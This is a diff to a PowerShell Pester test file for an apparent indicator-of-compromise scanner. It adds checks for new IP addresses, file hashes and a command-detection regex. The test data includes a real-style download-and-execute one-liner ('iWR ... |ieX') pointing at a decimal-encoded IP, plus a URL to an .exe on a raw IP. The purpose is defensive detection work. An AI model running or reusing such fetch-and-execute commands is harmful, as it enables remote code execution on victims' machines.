@@ -178,6 +178,13 @@ Describe 'Log and command patterns added in 1.1.0' {
         'http://84.32.70.155:23457/rs_pool_000.exe' | Should -Match $IpRegex
         'GET / 184.32.70.155 200' | Should -Not -Match $IpRegex
     }
+    It 'knows the December 11 additions' {
+        foreach ($ip in '64.204.80.111', '9.247.136.111', '198.211.100.122') { $IocIPs | Should -Contain $ip }
+        foreach ($ip in '192.0.2.12', '172.67.168.131', '52.247.250.166') { $IocIPs | Should -Not -Contain $ip }
+        foreach ($h in '02c0fd66befa3ef31122fa7dcecf43510c1f067e93e43a0427ef98a72bcdecb0', '86c594cadd28bae02a1e24e70b1de54e0858cd0cdc6f54047fba80a5924ed60b', '614d9655e4b4b5378a071b05249325c0458f56c2619e591073320fbbe4570903') { $IocHashes.ContainsKey($h) | Should -BeTrue }
+        'powershell -c "iWR -USEb http://3024601841:1999/c|ieX"' | Should -Match $CmdRegex
+        'powershell -c "iWR http://30246018419:1999/c"' | Should -Not -Match $CmdRegex
+    }
     It 'keeps researcher and legitimate domains out of the IoC list' {
         ($IocDomains -join ' ') | Should -Not -Match 'watchtowr|github\.com'
     }
